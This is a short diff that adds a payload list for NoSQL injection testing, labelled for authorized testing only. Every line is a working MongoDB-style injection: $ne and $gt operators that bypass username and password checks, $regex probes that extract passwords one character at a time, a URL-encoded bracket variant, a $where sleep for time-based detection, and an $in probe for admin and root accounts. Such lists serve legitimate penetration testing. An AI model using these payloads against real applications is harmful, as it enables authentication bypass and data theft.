@@ -1,0 +1,10 @@
+# NoSQL injection payloads (authorized testing only)
+{"$ne":null}
+{"$gt":""}
+{"$regex":"^a"}
+{"username":{"$ne":null},"password":{"$ne":null}}
+{"username":"admin","password":{"$gt":""}}
+username[$ne]=x&password[$ne]=x
+{"$where":"sleep(5000)"}
+{"password":{"$regex":"^a"}}
+{"username":{"$in":["admin","root"]}}
